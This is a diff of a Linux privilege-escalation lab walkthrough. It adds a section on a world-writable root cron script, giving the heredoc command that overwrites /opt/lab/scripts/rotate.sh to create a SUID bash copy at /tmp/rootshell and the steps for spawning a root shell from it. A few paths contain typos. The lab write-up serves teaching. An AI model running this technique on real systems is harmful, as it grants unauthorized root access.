@@ -97,7 +97,40 @@ Keep checking every minute with `ls -la /tmp/rootshell` to check the timestamp t
 <img width="919" height="143" alt="image" src="https://github.com/user-attachments/assets/561cbc35-5d33-47db-953c-a074b9791d23" />
 
 
-V4 Missing Cron Binary (agent)
+# V3 #Writeable Cron Script (rotate.sh)
+
+
+Vulnerability: World writable script executed by root cron
+
+Overwrite `rotate.shj` with a payload that creates a SUID bash shell
+
+```
+cat > /opt/lab/scripts/rotate.sh <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootshell && chmod u+s /tmp/rootshell
+EOF
+```
+
+Wait 5 minutes for cron to fire and check the timestamp
+
+`ls -la /tmp/rootshell`
+
+Once the timestamp updates, open the root shell:
+
+`tmp/rootshell -p
+id
+`
+
+<img width="919" height="143" alt="image" src="https://github.com/user-attachments/assets/c5ec3e5e-6a0c-4c39-ab22-c51b0918a36d" />
+
+
+
+
+
+
+
+
+# V4 Missing Cron Binary (agent)
 
 Vulnerability: Cron references a binary that doesn't exist in a writeable directory.
 
